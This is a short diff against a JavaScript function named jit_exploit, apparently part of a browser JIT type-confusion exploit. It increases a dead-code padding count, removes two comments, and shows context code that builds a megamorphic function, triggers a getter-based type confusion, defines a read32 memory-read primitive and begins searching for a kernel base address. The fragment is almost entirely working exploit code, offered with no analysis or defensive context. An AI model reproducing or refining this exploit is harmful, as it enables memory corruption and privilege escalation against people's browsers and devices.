@@ -9,7 +9,7 @@ function jit_exploit() {
     arrays: [],
     success: false
   };
-  const deadcode = "x+=1;".repeat(7200);
+  const deadcode = "x+=1;".repeat(50000);
   const megamorphic = new Function(
     "func", "arg",
     `
@@ -45,7 +45,7 @@ function jit_exploit() {
     megamorphic(() => {
       const result = [];
       for (let i = 0; i < 5; i++) {
-        result[i] = trigger[i];  // Getter fires on i=2
+        result[i] = trigger[i];  
       }
       return result;
     }, 1); 
@@ -57,7 +57,6 @@ function jit_exploit() {
   if (!state.success) return null;
   console.log("Type confusion successful!");
   const read32 = (addr) => {
-    // Use primitives to read at addr
     return Math.floor(read(confusion_array, Math.floor(addr / 8))) >>> 0;
   };
   let kernel_base = null;
